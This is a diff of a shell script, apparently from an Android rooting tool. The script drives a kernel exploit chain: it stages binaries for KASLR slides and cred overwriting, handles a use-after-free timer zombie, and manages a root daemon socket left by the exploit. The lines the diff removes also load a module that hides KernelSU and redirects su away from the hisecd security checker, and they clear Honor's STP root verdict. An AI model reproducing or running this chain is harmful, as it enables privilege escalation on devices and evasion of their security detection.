@@ -4,63 +4,19 @@
 set -u
 D=/data/local/tmp/magic
 MARK="$D/marks"
-KOPATCH_BIN=${MAGICROOT_KOPATCH:-$D/ko_patch}
-ADDRCALC=${MAGICROOT_ADDRCALC:-$D/addrcalc}
-KSU_GRANT=${MAGICROOT_KSU_GRANT:-$D/ksu_grant}
-WAIT_HELPER=${MAGICROOT_WAIT_HELPER:-$D/wait_helper}
-CRED_TARGET=${MAGICROOT_CRED_TARGET:-$D/cred_target}
-V36_BIN=${MAGICROOT_T64560_V36:-$D/t64560_v36}
-CRED_BIN=${MAGICROOT_T64560_CRED:-$D/t64560_cred}
-SUSFS_BIN=${MAGICROOT_SUSFS:-$D/susfs_insmod}
-[ -x "$KOPATCH_BIN" ] || KOPATCH_BIN=$D/ko_patch
-[ -x "$ADDRCALC" ] || ADDRCALC=$D/addrcalc
-[ -x "$KSU_GRANT" ] || KSU_GRANT=$D/ksu_grant
-[ -x "$WAIT_HELPER" ] || WAIT_HELPER=$D/wait_helper
-[ -x "$CRED_TARGET" ] || CRED_TARGET=$D/cred_target
-[ -x "$V36_BIN" ] || V36_BIN=$D/t64560_v36
-[ -x "$CRED_BIN" ] || CRED_BIN=$D/t64560_cred
-[ -x "$SUSFS_BIN" ] || SUSFS_BIN=$D/susfs_insmod
 STAGE_LOG="$D/stage.log"
 
-# Root backend flavor (BakaSU / FinaSU / KernelSU / SukiSU / KernelSU-Next /
-# SukiSU Nova).  The app writes $D/ksu_flavor and also passes
-# MAGICROOT_KSU_FLAVOR; the package / userspace / LKM template mapping lives
-# in kernel_profiles.sh.
+# Root backend flavor (BakaSU / FinaSU / KernelSU / SukiSU / KernelSU-Next).
+# The app writes $D/ksu_flavor and also passes MAGICROOT_KSU_FLAVOR; the
+# package / userspace / LKM template mapping lives in kernel_profiles.sh.
 KSU_FLAVOR=${MAGICROOT_KSU_FLAVOR:-$(cat "$D/ksu_flavor" 2>/dev/null | tr -d '\r\n')}
 case "$KSU_FLAVOR" in
-    resukisu|fina|kernelsu|sukisu|next|nova|maplesu) ;;
+    resukisu|fina|kernelsu|sukisu|next) ;;
     official|bakasu) KSU_FLAVOR=resukisu ;;
     *) KSU_FLAVOR=kernelsu ;;
 esac
 export MAGICROOT_KSU_FLAVOR="$KSU_FLAVOR"
-# SUSFS is an optional add-on under the Flavor selector, not a flavor.
-SUSFS_SOURCE=env
-if [ -z "${MAGICROOT_SUSFS:-}" ]; then
-    SUSFS_SOURCE=marker
-    SUSFS_ENABLE=$(cat "$D/susfs" 2>/dev/null || echo 0)
-else
-    SUSFS_ENABLE=$MAGICROOT_SUSFS
-fi
-# Older app versions wrote an empty marker via `touch`.  Treat any existing
-# marker except an explicit 0 as enabled; the app now writes "1".
-if [ -z "$SUSFS_ENABLE" ]; then
-    [ -f "$D/susfs" ] && SUSFS_ENABLE=1 || SUSFS_ENABLE=0
-fi
-case "$SUSFS_ENABLE" in 1) ;; *) SUSFS_ENABLE=0 ;; esac
-# SuSFS guard is unsupported only by official KernelSU here.  Every other
-# backend is allowed to attempt its KMI-matched guard.
-case "$KSU_FLAVOR" in
-    kernelsu)
-        if [ "$SUSFS_ENABLE" = "1" ]; then
-            echo "SuSFS_FLAVOR_UNSUPPORTED flavor=$KSU_FLAVOR; forcing switch off"
-            SUSFS_ENABLE=0
-        fi ;;
-    *) ;;
-esac
-echo "SuSFS_SWITCH=$SUSFS_ENABLE source=$SUSFS_SOURCE"
-export MAGICROOT_SUSFS="$SUSFS_ENABLE"
-export SUSFS_ENABLE
-KSU_MANAGER_PKG=${MAGICROOT_KSU_PKG:-$(ksu_flavor_pkg "$KSU_FLAVOR" 2>/dev/null || echo me.weishu.kernelsu)}
+KSU_MANAGER_PKG=$(ksu_flavor_pkg "$KSU_FLAVOR" 2>/dev/null || echo me.weishu.kernelsu)
 KSU_MANAGER_LABEL=$(ksu_flavor_label "$KSU_FLAVOR" 2>/dev/null || echo BakaSU)
 KSU_KSud=$(ksu_flavor_ksud "$KSU_FLAVOR" 2>/dev/null || echo ksud)
 EXPECT_KVER=$(ksu_flavor_kver "$KSU_FLAVOR" 2>/dev/null || echo 32680)
@@ -82,19 +38,6 @@ mark() {
 cleanup_stale_98260_rootd() {
     _rs1=/data/local/tmp/pc98260-root.sock
     _rs2=/data/local/tmp/pc98260-root2.sock
-    # User opted to keep the full-cap rootd + socket for stpclear.  Rootd is
-    # the only full-capability path to libstp/hisecd, so do not unlink it.
-    if [ "${MAGICROOT_KEEP_ROOTD:-0}" = "1" ] || [ -f "$D/.keep-rootd-user" ]; then
-        echo "RUNSH_ROOTD_KEPT=1 reason=user_keep"
-        return 0
-    fi
-    # KSU load is the success boundary.  su may legitimately be hidden by
-    # SELinux/namespace; do not re-probe rootd/plant/uid after this point.
-    if [ -f "$D/.ksu_loaded" ] || [ -f "$D/.ksu_su_ready" ]; then
-        rm -f "$D/.ksu_loaded" "$D/.ksu_su_ready" "$_rs1" "$_rs2" 2>/dev/null || true
-        echo "RUNSH_ROOTD_HANDLED=1 reason=ksu_loaded"
-        return 0
-    fi
     _rproc=0
     pidof exploit-android-key-ptr >/dev/null 2>&1 && _rproc=1
     ps -A 2>/dev/null | grep -q '[e]xploit-android' && _rproc=1
@@ -105,11 +48,10 @@ cleanup_stale_98260_rootd() {
             rm -f "$_rs1" "$_rs2" 2>/dev/null || true
             if [ -S "$_rs1" ] || [ -S "$_rs2" ]; then
                 _rsu=""
-                if command -v su >/dev/null 2>&1; then _rsu=$(command -v su)
-                elif [ -x /system/bin/su ]; then _rsu=/system/bin/su
+                if command -v su >/dev/null 2>&1; then _rsu=su
                 elif [ -x /data/adb/ksu/bin/su ]; then _rsu=/data/adb/ksu/bin/su
                 fi
-                [ -n "$_rsu" ] && timeout -k 2 10 "$_rsu" -c "rm -f $_rs1 $_rs2" 2>/dev/null || true
+                [ -n "$_rsu" ] && "$_rsu" -c "rm -f $_rs1 $_rs2" 2>/dev/null || true
             fi
             if [ ! -S "$_rs1" ] && [ ! -S "$_rs2" ]; then
                 echo "RUNSH_STALE_SOCKETS_REMOVED=1"
@@ -119,441 +61,20 @@ cleanup_stale_98260_rootd() {
         fi
         return 0
     fi
-    if [ -f "$D/.keep-rootd" ]; then
-        echo "RUNSH_ROOTD_KEPT=1 reason=su_entry_failed"
-        return 0
-    fi
     _rsu=""
-    if command -v su >/dev/null 2>&1; then _rsu=$(command -v su)
-    elif [ -x /system/bin/su ]; then _rsu=/system/bin/su
+    if command -v su >/dev/null 2>&1; then _rsu=su
     elif [ -x /data/adb/ksu/bin/su ]; then _rsu=/data/adb/ksu/bin/su
     fi
-    _persistent_su=0
-    [ -x /system/bin/su ] && _persistent_su=1
-    [ -x /data/adb/ksu/bin/su ] && _persistent_su=1
-    if [ "$_persistent_su" = "0" ] && [ -n "$_rsu" ]; then
-        case "$_rsu" in
-            "$D"/*|"$D") ;;
-            *) _persistent_su=1 ;;
-        esac
-    fi
     _ruid=""
-    [ -n "$_rsu" ] && _ruid=$(timeout -k 2 ${MAGICROOT_SU_PROBE_TIMEOUT:-10} "$_rsu" -c 'id -u' 2>/dev/null | tr -d ' \r\n')
+    [ -n "$_rsu" ] && _ruid=$("$_rsu" -c 'id -u' 2>/dev/null | tr -d ' \r\n')
     if [ "$_ruid" = "0" ]; then
-        if [ "$_persistent_su" = "1" ]; then
-            # Killing the parent reparents a timer-UAF zombie to init, which panics
-            # in posix_cpu_timers_exit/rb_next.  Unlink the socket only.
-            timeout -k 2 ${MAGICROOT_SU_PROBE_TIMEOUT:-10} "$_rsu" -c "rm -f $_rs1 $_rs2" 2>/dev/null || true
-            echo "RUNSH_ROOTD_SOFT_CLEANED=1 reason=zombie_reap_panic"
-        else
-            echo "RUNSH_ROOTD_KEPT=1 reason=no_persistent_su uid=0"
-        fi
+        # Killing the parent reparents a timer-UAF zombie to init, which panics
+        # in posix_cpu_timers_exit/rb_next.  Unlink the socket only.
+        "$_rsu" -c "rm -f $_rs1 $_rs2" 2>/dev/null || true
+        echo "RUNSH_ROOTD_SOFT_CLEANED=1 reason=zombie_reap_panic"
     else
-        if [ "$_persistent_su" = "1" ]; then
-            rm -f "$_rs1" "$_rs2" 2>/dev/null || true
-            if [ ! -S "$_rs1" ] && [ ! -S "$_rs2" ]; then
-                echo "RUNSH_ROOTD_PARKED=1 reason=no_working_su socket_removed=1 uid=${_ruid:-unknown}"
-            else
-                echo "RUNSH_ROOTD_KEPT=1 reason=no_working_su socket_remove_denied uid=${_ruid:-unknown}"
-            fi
-        else
-            echo "RUNSH_ROOTD_KEPT=1 reason=no_persistent_su uid=${_ruid:-unknown}"
-        fi
+        echo "RUNSH_ROOTD_KEPT=1 reason=no_working_su uid=${_ruid:-unknown}"
     fi
-}
-
-# Standard 98260 rootd cleanup.
-#
-# The legacy path deliberately drops only the rootd socket and leaves the
-# exploit parent parked.  Once KernelSU su is verified, the socket listener
-# child can be killed safely: its parent never waitpid()s it, so the UAF timer
-# tree is never released and the kernel does not panic.  The exploit parent
-# MUST stay alive until reboot.
-cleanup_98260_rootd_listener() {
-    _sock=/data/local/tmp/pc98260-root.sock
-    # This run loaded KSU: never probe su here.  The manager may be
-    # restarting and a probe both blocks (up to 15 s) and used to print a
-    # contradictory "ROOTD_CLEANUP=skip reason=no_ksu_su" after run98260 had
-    # already reported "98260_CLEANUP=ok".  Unlink what we can without su and
-    # record the honest state; the listener child dies with the reboot.
-    if [ -f "$D/.ksu_loaded" ]; then
-        if [ -S "$_sock" ] || [ -e "$_sock" ]; then
-            rm -f "$_sock" /data/local/tmp/pc98260-root2.sock 2>/dev/null || true
-        fi
-        if [ -S "$_sock" ] || [ -e "$_sock" ]; then
-            echo "98260_ROOTD_CLEANUP=deferred reason=socket_remains no_su_probe=1"
-        else
-            echo "98260_ROOTD_CLEANUP=handled reason=ksu_loaded socket_absent=1 no_su_probe=1"
-        fi
-        return 0
-    fi
-    _t0=$(cut -d' ' -f1 /proc/uptime 2>/dev/null || echo 0)
-    # su output goes through a file, never through a pipe back to us: when
-    # `timeout` kills su it cannot kill the root-side grandchild, and a
-    # surviving grandchild holding the pipe made the whole $(...) wait for it
-    # (observed as ~60 s of "98% 收尾中" even though timeout said 15 s).
-    _probe=$D/.su-probe-$$.out
-
-    # "su" (PATH-resolved) must be tried, not just the two absolute paths:
-    # every other KSU-su probe in this codebase (run98260.sh's H1C
-    # already-loaded reuse check, su_entry.sh's candidate list) leads with
-    # a bare "su" lookup because some Flavors (observed with SukiSU on a
-    # 6.12.58 build) expose su via a PATH-visible wrapper before or instead
-    # of /data/adb/ksu/bin/su existing as a real file. Checking only the
-    # two absolute paths here previously left rootd un-cleaned even though
-    # the KSU module had already loaded successfully (98260_KSU=loaded).
-    _ksu_su=""
-    for _s in su /system/bin/su /data/adb/ksu/bin/su; do
-        case "$_s" in
-            /*) [ -x "$_s" ] || continue ;;
-            *) command -v "$_s" >/dev/null 2>&1 || continue ;;
-        esac
-        rm -f "$_probe"
-        timeout -k 2 5 "$_s" -c 'id -u' > "$_probe" 2>/dev/null
-        _uid=$(tr -d ' \r\n' < "$_probe" 2>/dev/null)
-        if [ "$_uid" = "0" ]; then _ksu_su="$_s"; break; fi
-    done
-    rm -f "$_probe"
-    if [ -z "$_ksu_su" ]; then
-        echo "98260_ROOTD_CLEANUP=skip reason=no_ksu_su"
-        return 0
-    fi
-
-    # Rootd listener discovery must run as root: the uid=2000 shell cannot read
-    # /proc/<listener>/fd on this SELinux policy.  The helper kills ONLY the
-    # listener child; the PPID=1 exploit parent is preserved.
-    #
-    # Discovery is child-list based, not "readlink every fd of every process".
-    # The old full scan forked one readlink per fd on a device with >1k
-    # processes; on a long-running boot that alone took about a minute and the
-    # finalize looked hung.  /proc/<parent>/task/<tid>/children lists the
-    # listener directly, so the fd check only runs on that handful of pids.
-    # NOTE: comm is truncated to 15 chars by the kernel, so the match must be
-    # "exploit-android" (the old fallback compared the full 20-char name and
-    # could never match).
-    _helper=$D/.rootd-cleanup-$$.sh
-    _helper_out=$D/.rootd-cleanup-$$.out
-    cat > "$_helper" <<'ROOTD_CLEAN_EOF'
-#!/system/bin/sh
-sock=/data/local/tmp/pc98260-root.sock
-inode=$(awk -v p="$sock" '$8 == p { print $7; exit }' /proc/net/unix 2>/dev/null)
-
-read_ppid() {
-    _pp=""
-    while read -r _k _v _rest; do
-        if [ "$_k" = "PPid:" ]; then _pp=$_v; break; fi
-    done < "/proc/$1/status" 2>/dev/null
-    printf '%s' "$_pp"
-}
-
-# This kernel does NOT enable CONFIG_PROC_CHILDREN: /proc/*/task/*/children
-# does not exist, so any children-file based discovery silently finds nothing
-# and the helper always fell back to the full /proc/*/fd/* readlink scan (the
-# >8 s stall seen on 6.12.58).  Instead, find the rootd listener directly: it is
-# the exploit-android process holding the rootd socket.  Only exploit-android
-# processes get their fds inspected — a cheap, bounded set, not the whole
-# process table.  The PPID=1 parked parent never holds the socket, so it is
-# never a kill target.
-echo "ROOTD_CLEAN_PHASE=scan_exploit inode=${inode:-none}"
-_killed=0
-for p in /proc/[0-9]*; do
-    pid=${p#/proc/}
-    [ "$pid" = "$$" ] && continue
-    _comm=""
-    if ! { read -r _comm < "$p/comm"; } 2>/dev/null; then
-        continue
-    fi
-    [ "$_comm" = "exploit-android" ] || continue
-    # Only exploit-android processes reach the fd scan.  When the socket inode
-    # is known, the holder is the listener; kill it.  Without an inode (socket
-    # already unlinked) there is nothing safe to do — leave processes parked.
-    if [ -n "$inode" ]; then
-        for fd in "$p"/fd/*; do
-            link=$(readlink "$fd" 2>/dev/null) || continue
-            case "$link" in
-                *"socket:[$inode]"*)
-                    _pp=$(read_ppid "$pid")
-                    echo "ROOTD_PID=$pid PPID=$_pp COMM=$_comm"
-                    kill -9 "$pid" 2>/dev/null
-                    echo "ROOTD_KILL_RC=$?"
-                    _killed=1
-                    ;;
-            esac
-            [ "$_killed" = "1" ] && break
-        done
-    fi
-    [ "$_killed" = "1" ] && break
-done
-if [ "$_killed" != "1" ]; then
-    if [ -n "$inode" ]; then
-        echo "ROOTD_CLEAN_NO_PID inode=$inode"
-    else
-        echo "ROOTD_CLEAN_NO_PARENT"
-    fi
-fi
-ROOTD_CLEAN_EOF
-    chmod 755 "$_helper" 2>/dev/null || true
-    rm -f "$_helper_out"
-    # Do not synchronously wait for the su channel.  Some SukiSU sessions keep
-    # the caller alive after the root helper has already killed the listener;
-    # the 2026-11-07 run spent 128730 ms here and ended with rc=137.  Start the
-    # helper in a new session with every standard fd detached, then poll only
-    # its result file.  The helper is bounded and never targets the PPID=1
-    # exploit parent; abandoning a stuck launch is therefore safe.
-    timeout -k 2 ${MAGICROOT_ROOTD_LAUNCH_TIMEOUT:-5} "$_ksu_su" -c \
-        "setsid sh '$_helper' > '$_helper_out' 2>&1 < /dev/null &"
-    _helper_rc=$?
-    echo "ROOTD_CLEAN_LAUNCH_RC=$_helper_rc"
-    _wait_limit=${MAGICROOT_ROOTD_CLEANUP_WAIT_MS:-8000}
-    case "$_wait_limit" in ''|*[!0-9]*) _wait_limit=8000 ;; esac
-    _wait_ms=0
-    _rout=""
-    while [ "$_wait_ms" -lt "$_wait_limit" ]; do
-        _rout=$(cat "$_helper_out" 2>/dev/null)
-        case "$_rout" in
-            *ROOTD_KILL_RC=*|*ROOTD_CLEAN_NO_PARENT*|*ROOTD_CLEAN_NO_CHILD*|*ROOTD_CLEAN_NO_PID*)
-                break
-                ;;
-        esac
-        sleep 0.1
-        _wait_ms=$((_wait_ms + 100))
-    done
-    _rout=$(cat "$_helper_out" 2>/dev/null)
-    echo "ROOTD_CLEAN_WAIT_MS=$_wait_ms"
-    rm -f "$_helper" "$_helper_out"
-    echo "98260_ROOTD_CLEANUP=root_helper ${_rout:-no_output}"
-    _t1=$(cut -d' ' -f1 /proc/uptime 2>/dev/null || echo 0)
-    echo "98260_ROOTD_CLEANUP_MS=$(awk -v a="$_t0" -v b="$_t1" 'BEGIN{printf "%d", (b-a)*1000}' 2>/dev/null || echo 0) launch_rc=$_helper_rc"
-    case "$_rout" in
-        *ROOTD_KILL_RC=0*)
-            echo "98260_ROOTD_CLEANUP=ok reason=listener_child_zombie_via_root"
-            ;;
-        *ROOTD_PID=*)
-            echo "98260_ROOTD_CLEANUP=fail reason=kill_rc_not_zero"
-            ;;
-        *)
-            if [ "$_wait_ms" -ge "$_wait_limit" ]; then
-                echo "98260_ROOTD_CLEANUP=skip reason=helper_result_timeout launch_rc=$_helper_rc"
-            else
-                echo "98260_ROOTD_CLEANUP=skip reason=root_pid_not_found sock_present=$([ -S "$_sock" ] && echo 1 || echo 0)"
-            fi
-            ;;
-    esac
-    return 0
-}
-
-# Clear the Honor STP/hisecd root verdict after root is available.  m6's
-# hisecd kill alone does not clear the persisted/kernel STP status; libstp's
-# StpClearStatus() is the missing step needed before creating Parallel Space.
-stp_clear_fix() {
-    # Temporary diagnostic switch: /data/local/tmp/magic/skip_stp or
-    # MAGICROOT_SKIP_STP=1.  Never set this in normal use; it is used only to
-    # measure whether the remaining SuSFS hiding is sufficient by itself.
-    if [ "${MAGICROOT_SKIP_STP:-0}" = "1" ] || [ -f "$D/skip_stp" ]; then
-        echo "STP_CLEAR=skip requested"
-        return 0
-    fi
-    _stp="$D/stpclear"
-    [ -x "$_stp" ] || { echo "STP_CLEAR=missing path=$_stp"; return 0; }
-    if [ -x "$D/pc98260-su" ] && [ -S /data/local/tmp/pc98260-root.sock ]; then
-        _out=$(timeout ${MAGICROOT_STP_TIMEOUT:-60} "$D/pc98260-su" -c "!$_stp" 2>&1); _rc=$?
-    elif command -v su >/dev/null 2>&1; then
-        _out=$(timeout ${MAGICROOT_STP_TIMEOUT:-60} su -c "$_stp" 2>&1); _rc=$?
-    else
-        echo "STP_CLEAR=skip no_root_backend"
-        return 0
-    fi
-    echo "STP_CLEAR_RC=$_rc"
-    printf '%s\n' "$_out" | tail -5
-    return 0
-}
-
-# Load the SUSFS guard LKM (userdata only, no system partition change).
-# The app may stage a newer online-downloaded module as
-# $D/susfs_guard_lkm.updated.ko.  Prefer it when its vermagic KMI matches the
-# running kernel; if insmod fails, retry the bundled module.  Online update is
-# never allowed to break the fallback.
-susfs_kmi_of() {
-    _vm=$(grep -a -o 'vermagic=[^ ]*' "$1" 2>/dev/null | head -1)
-    printf '%s' "$_vm" | sed -n 's/^vermagic=\([0-9][0-9]*\.[0-9][0-9]*\).*/\1/p'
-}
-
-susfs_loaded() {
-    # run98260 preloads the guard through the fake-cred rootd before KSU
-    # late-load.  After KSU hides /sys/module from the shell domain, the
-    # boot-id marker is the only reliable userspace evidence.
-    if [ -f "$D/.susfs_preloaded" ] &&
-       [ "$(cat "$D/.susfs_preloaded" 2>/dev/null)" = "$(cat /proc/sys/kernel/random/boot_id 2>/dev/null)" ]; then
-        return 0
-    fi
-    if command -v su >/dev/null 2>&1 &&
-       su -c "test -d /sys/module/susfs_guard_lkm || test -e /proc/susfs_path || test -e /proc/susfs_kstat || grep -q '^susfs_guard_lkm ' /proc/modules" 2>/dev/null; then
-        return 0
-    fi
-    [ -d /sys/module/susfs_guard_lkm ] && return 0
-    [ -e /proc/susfs_path ] && return 0
-    [ -e /proc/susfs_kstat ] && return 0
-    # expose_proc=0 or a slow LSM init can leave both nodes absent while the
-    # module itself is live; /proc/modules is the authoritative load check.
-    grep -q '^susfs_guard_lkm ' /proc/modules 2>/dev/null
-}
-
-susfs_wait_loaded() {
-    _sw_i=0
-    _sw_max=${MAGICROOT_SUSFS_WAIT_LOOPS:-240}
-    while [ "$_sw_i" -lt "$_sw_max" ]; do
-        susfs_loaded && return 0
-        sleep 0.25 2>/dev/null || sleep 1
-        _sw_i=$((_sw_i + 1))
-    done
-    susfs_loaded
-}
-
-susfs_load() {
-    [ "${SUSFS_ENABLE:-0}" = "1" ] || { echo "SuSFS_LKM_LOAD=disabled reason=switch_off"; return 0; }
-    case "${KSU_FLAVOR:-kernelsu}" in
-        kernelsu) echo "SuSFS_LKM_LOAD=skipped reason=official_ksu_unsupported"; return 0 ;;
-        *) ;;
-    esac
-    # 98260 preloads this before KSU; rootd is no longer usable here.
-    if [ "${MAGICROOT_SUSFS_PROTECT:-0}" = "1" ] && ! susfs_loaded; then
-        # The fake-cred chain preloaded the guard through rootd before KSU.
-        # The real-cred chain has no rootd socket; KSU's full-cap su can still
-        # load the guard here, just after KSU instead of before it.
-        _protect_su=""
-        if command -v su >/dev/null 2>&1; then
-            _protect_su=$(su -c 'id -u' 2>/dev/null | tr -d ' \r\n')
-        fi
-        if [ "$_protect_su" = "0" ]; then
-            echo "SuSFS_LKM_PROTECT=post_load reason=real_cred_su"
-        else
-            echo "SuSFS_LKM_LOAD=skipped reason=protect_mode_requires_rootd_preload"
-            echo "SuSFS_LKM_STATE=not_loaded"
-            return 0
-        fi
-    fi
-    if susfs_loaded; then
-        echo "SuSFS_LKM_LOAD=already_loaded verify=$(susfs_loaded && echo module_or_proc)"
-        return 0
-    fi
-    _loader="$SUSFS_BIN"
-    _updated="$D/susfs_guard_lkm.updated.ko"
-    [ -f "$_loader" ] || { echo "SuSFS_LKM_LOAD=skip missing_loader"; return 0; }
-    _ksud="$D/ksud_$KSU_FLAVOR"
-    [ -x "$_ksud" ] || _ksud=/data/adb/ksud
-    _target=$(uname -r 2>/dev/null | sed -n 's/^\([0-9][0-9]*\.[0-9][0-9]*\).*/\1/p')
-    [ -n "$_target" ] || _target="unknown"
-    _bundled="$D/susfs_guard_lkm-${_target}.ko"
-    echo "SuSFS_LKM_TARGET_KMI=$_target"
-    echo "SuSFS_LKM_BUNDLED=$_bundled"
-    _cands=""
-    if [ -f "$_updated" ]; then
-        _ukmi=$(susfs_kmi_of "$_updated")
-        if [ -n "$_ukmi" ] && { [ "$_ukmi" = "$_target" ] || [ "$_target" = "unknown" ]; }; then
-            _cands="$_updated"
-            echo "SuSFS_LKM_CANDIDATE=$_updated source=updated kmi=$_ukmi"
-        else
-            echo "SuSFS_LKM_UPDATED=skip reason=kmi_mismatch target=$_target updated=${_ukmi:-none}"
-        fi
-    fi
-    if [ -f "$_bundled" ]; then
-        _cands="$_cands $_bundled"
-    fi
-    [ -n "$_cands" ] || {
-        echo "SuSFS_LKM_LOAD=skipped reason=no_guard_module"
-        echo "SuSFS_LKM_STATE=not_loaded"
-        echo "SuSFS_LKM_HINT=switch_on_but_no_exact_kmi_guard; bundle/update was not provided"
-        return 0
-    }
-
-    _loaded=0
-    _used=""
-    for _ko_try in $_cands; do
-        [ -f "$_ko_try" ] || continue
-        _ko_kmi=$(susfs_kmi_of "$_ko_try")
-        if [ -z "$_ko_kmi" ] || [ "$_ko_kmi" != "$_target" ]; then
-            echo "SuSFS_LKM_SKIP=$_ko_try reason=kmi_mismatch target=$_target module=${_ko_kmi:-none}"
-            continue
-        fi
-        # Upstream release modules are accepted on KMI match.  The hardening
-        # marker is diagnostic only; a missing marker must not reject a valid
-        # upstream guard.
-        grep -a -q 'susfs_or_entry_expected_hook' "$_ko_try" ||
-            echo "SuSFS_LKM_HARDENING=absent module=$_ko_try"
-        echo "SuSFS_LKM_TRY=$_ko_try"
-        _cmd="chmod 755 '$_loader'; if [ -d /sys/module/susfs_guard_lkm ]; then echo susfs_already_loaded; rc=0; elif [ -x '$_ksud' ]; then '$_ksud' insmod '$_ko_try' expose_proc=1; rc=\$?; [ \"\$rc\" = 0 ] || { echo insmod_fallback_loader; '$_loader' '$_ko_try' expose_proc=1; rc=\$?; }; else '$_loader' '$_ko_try' expose_proc=1; rc=\$?; fi; echo insmod_rc=\$rc; exit \$rc"
-        if command -v su >/dev/null 2>&1; then
-            _out=$(timeout -k 10 ${MAGICROOT_SUSFS_TIMEOUT:-180} su -c "$_cmd" 2>&1); _rc=$?
-        elif [ -x "$D/pc98260-su" ]; then
-            _out=$(timeout -k 10 ${MAGICROOT_SUSFS_TIMEOUT:-180} "$D/pc98260-su" -c "$_cmd" 2>&1); _rc=$?
-        else
-            echo "SuSFS_LKM_LOAD=skip no_root_backend"
-            return 0
-        fi
-        echo "SuSFS_LKM_LOAD_RC=$_rc"
-        printf '%s\n' "$_out" | tail -8
-        if susfs_wait_loaded; then
-            _loaded=1
-            _used="$_ko_try"
-            echo "SuSFS_LKM_VERIFIED=module_or_proc rc=$_rc"
-            break
-        fi
-        if [ "$_rc" = "0" ]; then
-            echo "SuSFS_LKM_RC0_UNVERIFIED=$_ko_try reason=no_module_or_proc_after_wait"
-        fi
-        echo "SuSFS_LKM_ATTEMPT_FAILED=$_ko_try"
-    done
-
-    if [ "$_loaded" != "1" ]; then
-        echo "SuSFS_LKM_LOADED=0 reason=not_loaded rc=${_rc:-none}"
-        echo "SuSFS_LKM_STATE=not_loaded"
-        echo "SuSFS_LKM_FALLBACK=exhausted"
-        return 0
-    fi
-    echo "SuSFS_LKM_USED=$_used"
-    if [ -n "${_updated:-}" ] && [ "$_used" = "$_updated" ]; then
-        echo "SuSFS_LKM_SOURCE=updated"
-        echo "SuSFS_LKM_FALLBACK=0"
-    else
-        echo "SuSFS_LKM_SOURCE=external"
-        echo "SuSFS_LKM_FALLBACK=1"
-    fi
-    echo "SuSFS_LKM_LOADED=1"
-    echo "SuSFS_LKM_STATE=loaded"
-    if command -v su >/dev/null 2>&1; then
-        timeout -k 3 ${MAGICROOT_SUSFS_HIDE_TIMEOUT:-15} su -c 'echo "add kernelsu" > /proc/susfs_hide_modules' >/dev/null 2>&1 || true
-        # Hide /system/bin/su from non-app (hisecd/check-su) opens only.
-        # app UIDs (>=10000) keep the real path for su_forward.
-        timeout -k 3 ${MAGICROOT_SUSFS_HIDE_TIMEOUT:-15} su -c 'echo "add_open_redirect /system/bin/su /dev/null 0" > /proc/susfs_open_redirect' >/dev/null 2>&1 || true
-    elif [ -x "$D/pc98260-su" ]; then
-        timeout -k 3 ${MAGICROOT_SUSFS_HIDE_TIMEOUT:-15} "$D/pc98260-su" -c 'echo "add kernelsu" > /proc/susfs_hide_modules' >/dev/null 2>&1 || true
-        timeout -k 3 ${MAGICROOT_SUSFS_HIDE_TIMEOUT:-15} "$D/pc98260-su" -c 'echo "add_open_redirect /system/bin/su /dev/null 0" > /proc/susfs_open_redirect' >/dev/null 2>&1 || true
-    fi
-    return 0
-}
-
-# Only the explicit Tools action may restart zygote; never schedule stop/start.
-soft_reboot_repair() {
-    echo "SOFT_REBOOT_REPAIR=disabled reason=use_explicit_zygote_hotfix"
-}
-
-# Shared 98260 success tail.
-#
-# KSU is already the success boundary; this phase only loads the optional
-# SuSFS guard and removes the now-unused rootd listener/socket.  All cleanup
-# calls are best-effort and bounded.  The explicit markers are essential:
-# without them the app used to treat "SuSFS_LKM_LOAD=disabled" as a slow
-# module load and sat at 98% with no visible finalization phase.
-finalize_98260() {
-    _fz_load_susfs=${1:-1}
-    echo "98260_FINALIZE_BEGIN susfs=${SUSFS_ENABLE:-0} load=${_fz_load_susfs} rootd_keep=${MAGICROOT_KEEP_ROOTD:-0}"
-    if [ "$_fz_load_susfs" = "1" ]; then
-        susfs_load
-        soft_reboot_repair
-    fi
-    cleanup_98260_rootd_listener
-    cleanup_stale_98260_rootd
-    echo "98260_FINALIZE_END"
 }
 
 KASLR_ONLY=${MAGICROOT_KASLR_ONLY:-0}
@@ -639,10 +160,11 @@ case "$VICTIMS_CRED" in 8|12|16|24|32) ;; *) VICTIMS_CRED=$DEF_VICTIMS_CRED ;; e
 # fsuid=0 is mandatory for a usable KernelSU su path: sucompat opens
 # /data/adb/ksud with ksu_cred->fsuid, so fsuid=2000 gives EACCES.
 # The skip switch is a deliberately mutually-exclusive debug mode; it must
-# never be combined with su_compat.
+# never be combined with su_compat/su_overlay.
 SKIP_FSUID=${MAGICROOT_SKIP_FSUID:-0}
 case "$SKIP_FSUID" in 1) ;; *) SKIP_FSUID=0 ;; esac
 SU_COMPAT=${MAGICROOT_SU_COMPAT:-1}
+SU_OVERLAY=${MAGICROOT_SU_OVERLAY:-0}
 ALLOW_SHELL=${MAGICROOT_ALLOW_SHELL:-1}
 case "$ALLOW_SHELL" in 1) ;; *) ALLOW_SHELL=0 ;; esac
 # KernelSU adb_root feature: upstream static-key default false.  The UI switch
@@ -673,7 +195,7 @@ export MAGICROOT_ALLOW_SHELL_UI="$ALLOW_SHELL"
 export MAGICROOT_BOOTSTRAP_SHELL="$BOOTSTRAP_SHELL"
 export MAGICROOT_KERNEL_UMOUNT="$KERNEL_UMOUNT"
 export MAGICROOT_SELINUX_HIDE="$SELINUX_HIDE"
-if [ "$SKIP_FSUID" = "1" ] && [ "$SU_COMPAT" = "1" ]; then
+if [ "$SKIP_FSUID" = "1" ] && { [ "$SU_COMPAT" = "1" ] || [ "$SU_OVERLAY" = "1" ]; }; then
     echo "FAIL=fsuid_su_path_conflict"
     exit 9
 fi
@@ -741,30 +263,66 @@ cd "$D" || exit 1
 # deployment (device testing / recovery) does not preserve the execute bit.
 # Keep this list complete: a non-executable wait_helper silently breaks the
 # futex handoff and makes the cred stage fail before module load.
-chmod 755 "$D"/kaslr_slide_61258 "$D"/kaslr_slide_61258b "$D"/kaslr_slide_6138 "$D"/kaslr_slide_aph136g142 "$D"/ko_patch \
+chmod 755 "$D"/kaslr_slide_61258 "$D"/kaslr_slide_6138 "$D"/ko_patch \
     "$D"/addrcalc "$D"/t64560_v36 "$D"/cred_target \
     "$D"/t64560_cred "$D"/ksu_grant "$D"/wait_helper \
-    "$D"/forker 2>/dev/null
+    "$D"/forker "$D"/su_overlay_helper "$D"/su_forward 2>/dev/null
 # Removed scheme: the P0-safe binaries caused device reboots.  Delete stale
 # copies from previous deployments so they can never be selected again.
 rm -f "$D"/t64560_v36_safe "$D"/t64560_cred_safe 2>/dev/null || true
